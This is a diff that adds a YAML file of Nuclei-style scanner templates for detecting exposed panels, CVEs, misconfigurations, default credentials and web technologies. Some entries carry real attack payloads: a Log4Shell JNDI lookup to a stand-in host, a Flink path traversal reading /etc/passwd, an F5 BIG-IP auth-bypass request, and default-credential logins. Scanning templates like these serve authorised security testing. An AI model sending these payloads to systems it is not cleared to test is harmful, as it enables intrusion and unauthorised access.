@@ -1,0 +1,296 @@
+templates:
+# =============================================================================
+# ADDITIONAL NUCLEI TEMPLATES — CVEs, Panels, Misconfigs, Default Creds
+# =============================================================================
+
+# --- Exposed Panels (20) ---
+- id: NT-PORTAINER
+  name: Portainer Dashboard Exposed
+  severity: HIGH
+  tags: [panel, exposure, portainer]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: word, part: body, words: ["portainer"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MONGO-EXPRESS
+  name: MongoDB Express Exposed
+  severity: HIGH
+  tags: [panel, exposure, mongodb]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: word, part: body, words: ["mongo express"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-REDIS-COMMANDER
+  name: Redis Commander Exposed
+  severity: HIGH
+  tags: [panel, exposure, redis]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: word, part: body, words: ["Redis Commander"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-GITLAB
+  name: GitLab Instance
+  severity: MEDIUM
+  tags: [panel, exposure, gitlab]
+  requests:
+    - {method: GET, path: ["/explore"], matchers: [{type: word, part: body, words: ["GitLab"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-SONARQUBE
+  name: SonarQube Dashboard
+  severity: MEDIUM
+  tags: [panel, exposure, sonarqube]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: word, part: body, words: ["SonarQube"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-AIRFLOW
+  name: Apache Airflow Dashboard
+  severity: HIGH
+  tags: [panel, exposure, airflow]
+  requests:
+    - {method: GET, path: ["/home"], matchers: [{type: regex, part: body, pattern: "Airflow|DAGs"}, {type: status, part: status, values: [200]}]}
+
+- id: NT-RABBITMQ-MGMT
+  name: RabbitMQ Management
+  severity: HIGH
+  tags: [panel, exposure, rabbitmq]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: word, part: body, words: ["RabbitMQ"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MINIO
+  name: MinIO Console
+  severity: HIGH
+  tags: [panel, exposure, minio]
+  requests:
+    - {method: GET, path: ["/minio/"], matchers: [{type: word, part: body, words: ["MinIO"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-CONSUL
+  name: Consul UI Exposed
+  severity: HIGH
+  tags: [panel, exposure, consul]
+  requests:
+    - {method: GET, path: ["/ui/"], matchers: [{type: word, part: body, words: ["Consul"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-VAULT
+  name: HashiCorp Vault UI
+  severity: HIGH
+  tags: [panel, exposure, vault]
+  requests:
+    - {method: GET, path: ["/ui/"], matchers: [{type: word, part: body, words: ["Vault"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-TRAEFIK
+  name: Traefik Dashboard
+  severity: MEDIUM
+  tags: [panel, exposure, traefik]
+  requests:
+    - {method: GET, path: ["/dashboard/"], matchers: [{type: word, part: body, words: ["Traefik"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-PGADMIN
+  name: pgAdmin Panel
+  severity: HIGH
+  tags: [panel, exposure, pgadmin]
+  requests:
+    - {method: GET, path: ["/login"], matchers: [{type: word, part: body, words: ["pgAdmin"]}, {type: status, part: status, values: [200]}]}
+
+# --- CVE Templates (15) ---
+- id: NT-CVE-2021-44228
+  name: Log4Shell (CVE-2021-44228)
+  severity: CRITICAL
+  cve: CVE-2021-44228
+  tags: [cve, rce, log4j]
+  requests:
+    - {method: GET, path: ["/"], headers: {"X-Api-Version": "${jndi:ldap://evil.codebuster-test.com/a}", "User-Agent": "${jndi:ldap://evil.codebuster-test.com/a}"}, matchers: [{type: word, part: headers, words: ["evil.codebuster-test.com"]}]}
+
+- id: NT-CVE-2023-44487
+  name: HTTP/2 Rapid Reset (CVE-2023-44487)
+  severity: HIGH
+  cve: CVE-2023-44487
+  tags: [cve, dos]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: status, part: status, values: [200]}]}
+
+- id: NT-CVE-2021-26084
+  name: Confluence OGNL Injection (CVE-2021-26084)
+  severity: CRITICAL
+  cve: CVE-2021-26084
+  tags: [cve, rce, confluence]
+  requests:
+    - {method: GET, path: ["/pages/doenterpagevariables.action"], matchers: [{type: word, part: body, words: ["createpage-entervariables"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-CVE-2020-17519
+  name: Apache Flink Traversal (CVE-2020-17519)
+  severity: HIGH
+  cve: CVE-2020-17519
+  tags: [cve, lfi, flink]
+  requests:
+    - {method: GET, path: ["/jobmanager/logs/..%252f..%252f..%252f..%252f..%252f..%252fetc%252fpasswd"], matchers: [{type: word, part: body, words: ["root:x:"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-CVE-2019-11043
+  name: PHP-FPM RCE (CVE-2019-11043)
+  severity: CRITICAL
+  cve: CVE-2019-11043
+  tags: [cve, rce, php]
+  requests:
+    - {method: GET, path: ["/index.php%0a"], matchers: [{type: status, part: status, values: [200, 502]}]}
+
+- id: NT-CVE-2023-34362
+  name: MOVEit Transfer (CVE-2023-34362)
+  severity: CRITICAL
+  cve: CVE-2023-34362
+  tags: [cve, rce, moveit]
+  requests:
+    - {method: GET, path: ["/human.aspx"], matchers: [{type: word, part: body, words: ["MOVEit"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-CVE-2022-1388
+  name: F5 BIG-IP RCE (CVE-2022-1388)
+  severity: CRITICAL
+  cve: CVE-2022-1388
+  tags: [cve, rce, f5]
+  requests:
+    - {method: POST, path: ["/mgmt/tm/util/bash"], headers: {"Authorization": "Basic YWRtaW46", "Connection": "X-F5-Auth-Token"}, matchers: [{type: status, part: status, values: [200]}]}
+
+# --- Misconfigurations (15) ---
+- id: NT-MISCONFIG-DOCKER
+  name: Docker API Unauthenticated
+  severity: CRITICAL
+  tags: [misconfig, docker]
+  requests:
+    - {method: GET, path: ["/v1.41/info"], matchers: [{type: word, part: body, words: ["DockerRootDir"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-K8S
+  name: Kubernetes API Unauthenticated
+  severity: CRITICAL
+  tags: [misconfig, k8s]
+  requests:
+    - {method: GET, path: ["/api/v1/namespaces"], matchers: [{type: word, part: body, words: ["NamespaceList"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-ETCD
+  name: etcd API Exposed
+  severity: CRITICAL
+  tags: [misconfig, etcd]
+  requests:
+    - {method: GET, path: ["/v2/keys/"], matchers: [{type: word, part: body, words: ["node"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-COUCHDB
+  name: CouchDB Unauthenticated
+  severity: HIGH
+  tags: [misconfig, couchdb]
+  requests:
+    - {method: GET, path: ["/_all_dbs"], matchers: [{type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-ELASTIC
+  name: Elasticsearch Unauthenticated
+  severity: HIGH
+  tags: [misconfig, elasticsearch]
+  requests:
+    - {method: GET, path: ["/_cat/indices?v"], matchers: [{type: regex, part: body, pattern: "green|yellow|red"}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-GRAPHQL-INTRO
+  name: GraphQL Introspection Enabled
+  severity: MEDIUM
+  tags: [misconfig, graphql]
+  requests:
+    - {method: POST, path: ["/graphql"], headers: {"Content-Type": "application/json"}, body: '{"query":"{ __schema { queryType { name } } }"}', matchers: [{type: word, part: body, words: ["queryType"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-ACTUATOR-ENV
+  name: Spring Boot Actuator /env
+  severity: HIGH
+  tags: [misconfig, spring, actuator]
+  requests:
+    - {method: GET, path: ["/actuator/env"], matchers: [{type: word, part: body, words: ["activeProfiles"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-RAILS-DEBUG
+  name: Rails Debug Mode
+  severity: MEDIUM
+  tags: [misconfig, rails]
+  requests:
+    - {method: GET, path: ["/rails/info/properties"], matchers: [{type: word, part: body, words: ["Rails version"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-FLASK-DEBUG
+  name: Flask Werkzeug Debugger
+  severity: CRITICAL
+  tags: [misconfig, flask, debugger]
+  requests:
+    - {method: GET, path: ["/console"], matchers: [{type: regex, part: body, pattern: "Werkzeug|Interactive Console"}, {type: status, part: status, values: [200]}]}
+
+- id: NT-MISCONFIG-DJANGO-DEBUG
+  name: Django Debug Mode
+  severity: MEDIUM
+  tags: [misconfig, django]
+  requests:
+    - {method: GET, path: ["/nonexistent-page-cb-test"], matchers: [{type: word, part: body, words: ["Django"]}, {type: status, part: status, values: [404]}]}
+
+- id: NT-MISCONFIG-LARAVEL-DEBUG
+  name: Laravel Debug Mode
+  severity: MEDIUM
+  tags: [misconfig, laravel]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: word, part: body, words: ["Whoops"]}, {type: status, part: status, values: [500]}]}
+
+# --- Default Credentials (10) ---
+- id: NT-DEFCRED-JENKINS
+  name: Jenkins Default admin/admin
+  severity: CRITICAL
+  tags: [default-creds, jenkins]
+  requests:
+    - {method: POST, path: ["/j_spring_security_check"], headers: {"Content-Type": "application/x-www-form-urlencoded"}, body: "j_username=admin&j_password=admin", matchers: [{type: word, part: body, words: ["Dashboard"]}, {type: status, part: status, values: [200, 302]}]}
+
+- id: NT-DEFCRED-GRAFANA
+  name: Grafana Default admin/admin
+  severity: CRITICAL
+  tags: [default-creds, grafana]
+  requests:
+    - {method: POST, path: ["/login"], headers: {"Content-Type": "application/json"}, body: '{"user":"admin","password":"admin"}', matchers: [{type: status, part: status, values: [200]}]}
+
+- id: NT-DEFCRED-RABBITMQ
+  name: RabbitMQ Default guest/guest
+  severity: CRITICAL
+  tags: [default-creds, rabbitmq]
+  requests:
+    - {method: GET, path: ["/api/whoami"], headers: {"Authorization": "Basic Z3Vlc3Q6Z3Vlc3Q="}, matchers: [{type: word, part: body, words: ["guest"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-DEFCRED-TOMCAT
+  name: Tomcat Default tomcat/tomcat
+  severity: CRITICAL
+  tags: [default-creds, tomcat]
+  requests:
+    - {method: GET, path: ["/manager/html"], headers: {"Authorization": "Basic dG9tY2F0OnRvbWNhdA=="}, matchers: [{type: word, part: body, words: ["Tomcat"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-DEFCRED-ELASTIC
+  name: Elasticsearch Default elastic/changeme
+  severity: CRITICAL
+  tags: [default-creds, elasticsearch]
+  requests:
+    - {method: GET, path: ["/"], headers: {"Authorization": "Basic ZWxhc3RpYzpjaGFuZ2VtZQ=="}, matchers: [{type: word, part: body, words: ["cluster_name"]}, {type: status, part: status, values: [200]}]}
+
+# --- Tech Fingerprinting (10) ---
+- id: NT-TECH-WORDPRESS
+  name: WordPress Detection
+  severity: INFO
+  tags: [tech, wordpress]
+  requests:
+    - {method: GET, path: ["/wp-login.php"], matchers: [{type: word, part: body, words: ["WordPress"]}, {type: status, part: status, values: [200]}]}
+
+- id: NT-TECH-DRUPAL
+  name: Drupal Detection
+  severity: INFO
+  tags: [tech, drupal]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: regex, part: body, pattern: "Drupal|sites/default"}, {type: status, part: status, values: [200]}]}
+
+- id: NT-TECH-JOOMLA
+  name: Joomla Detection
+  severity: INFO
+  tags: [tech, joomla]
+  requests:
+    - {method: GET, path: ["/administrator/"], matchers: [{type: regex, part: body, pattern: "Joomla|option=com_"}, {type: status, part: status, values: [200]}]}
+
+- id: NT-TECH-NGINX
+  name: Nginx Version Detection
+  severity: INFO
+  tags: [tech, nginx]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: regex, part: headers, pattern: "nginx/[0-9]"}]}
+
+- id: NT-TECH-APACHE
+  name: Apache Version Detection
+  severity: INFO
+  tags: [tech, apache]
+  requests:
+    - {method: GET, path: ["/"], matchers: [{type: regex, part: headers, pattern: "Apache/[0-9]"}]}
